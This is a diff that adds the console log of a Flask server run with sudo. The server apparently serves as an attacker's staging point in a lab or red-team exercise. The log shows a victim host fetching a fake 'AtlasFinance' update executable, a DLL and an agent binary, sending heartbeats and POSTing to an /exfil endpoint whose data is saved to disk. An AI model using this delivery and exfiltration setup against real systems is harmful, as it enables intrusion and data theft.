@@ -1,0 +1,46 @@
+cd /var/www/html
+sudo python3 app.py
+ * Serving Flask app 'app'
+ * Debug mode: off
+WARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.
+ * Running on all addresses (0.0.0.0)
+ * Running on http://127.0.0.1:80
+ * Running on http://192.168.222.138:80
+Press CTRL+C to quit
+192.168.56.20 - - [20/Dec/2026 19:32:49] "GET /update.iso HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:33:36] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:34:04] "GET /AtlasUpdate.dll HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:34:04] "GET /heartbeat HTTP/1.1" 200 -
+[INFO] Reçu 0 octets -> sauvegardé dans /var/www/html/exfil/exfil_1797795249585_0.bin
+192.168.56.20 - - [20/Dec/2026 19:34:09] "POST /exfil HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:34:10] "GET /sandcat.bin HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:34:16] "GET /heartbeat HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:35:17] "GET /target HTTP/1.1" 200 -
+[INFO] Reçu 49 octets -> sauvegardé dans /var/www/html/exfil/exfil_1797795317089_49.bin
+192.168.56.20 - - [20/Dec/2026 19:35:17] "POST /exfil HTTP/1.1" 200 -
+[INFO] Reçu 49 octets -> sauvegardé dans /var/www/html/exfil/exfil_1797795317122_49.bin
+192.168.56.20 - - [20/Dec/2026 19:35:17] "POST /exfil HTTP/1.1" 200 -
+[INFO] Reçu 49 octets -> sauvegardé dans /var/www/html/exfil/exfil_1797795317159_49.bin
+192.168.56.20 - - [20/Dec/2026 19:35:17] "POST /exfil HTTP/1.1" 200 -
+[INFO] Reçu 49 octets -> sauvegardé dans /var/www/html/exfil/exfil_1797795317193_49.bin
+192.168.56.20 - - [20/Dec/2026 19:35:17] "POST /exfil HTTP/1.1" 200 -
+[INFO] Reçu 50 octets -> sauvegardé dans /var/www/html/exfil/exfil_1797795317230_50.bin
+192.168.56.20 - - [20/Dec/2026 19:35:17] "POST /exfil HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:35:18] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:36:02] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:36:04] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:36:05] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:36:05] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:36:25] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:37:03] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:37:03] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:37:12] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:37:34] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:37:59] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:38:26] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:40:27] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:44:31] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:47:01] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:47:01] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:48:51] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
+192.168.56.20 - - [20/Dec/2026 19:48:51] "GET /AtlasFinance_Update_v2.3.exe HTTP/1.1" 200 -
